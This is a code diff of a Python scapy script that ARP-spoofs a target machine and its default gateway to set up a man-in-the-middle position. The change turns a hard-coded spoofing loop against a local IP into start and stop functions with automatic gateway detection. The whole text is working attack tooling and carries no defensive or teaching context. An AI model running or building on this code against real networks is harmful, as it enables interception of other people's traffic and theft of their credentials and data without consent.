@@ -1,8 +1,6 @@
 import scapy.all as scapy
-from time import sleep
-# import sniffer
+import threading
 
-# scapy.conf.iface = r'\Device\NPF_{164B9E60-FC9B-465E-B76B-08C10EFB2839}'
 scapy.conf.iface = 'Ethernet'
 
 def spoof(target_ip, target_mac, spoof_ip):
@@ -13,7 +11,7 @@ def spoof(target_ip, target_mac, spoof_ip):
 
 def get_mac(ip):
     arp_request = scapy.Ether(dst="ff:ff:ff:ff:ff:ff") / scapy.ARP(pdst=ip)
-    reply, _ = scapy.srp(arp_request, timeout=3)
+    reply, _ = scapy.srp(arp_request, timeout=3, verbose=0)
     
     if reply:
         return reply[0][1].src
@@ -28,14 +26,21 @@ def wait_till_mac_found(ip):
     print(f'target mac address is {mac}\n\n')
     return mac
 
-target_ip = '192.168.1.227'
-gateway_ip = '192.168.1.1'
 
-target_mac = wait_till_mac_found(target_ip)
-gateway_mac = wait_till_mac_found(gateway_ip)
+def get_default_gateway():
+    ip = scapy.conf.route.route("0.0.0.0")[2]  # index 2 = gateway IP
+    return ip
 
-while True:
-    spoof(target_ip, target_mac, gateway_ip)
-    spoof(gateway_ip, gateway_mac, target_ip)
-    print('spoofing is active')
-    # sleep(1)
+stop_event = threading.Event()
+
+def stop():
+    stop_event.set()
+
+def start(target_ip, default_gateway, target_mac, gateway_mac):
+    print('mitm started')
+    while not stop_event.is_set():
+        spoof(target_ip, target_mac, default_gateway)
+        spoof(default_gateway, gateway_mac, target_ip)
+
+    stop_event.clear()
+    print('stopped spoofing')
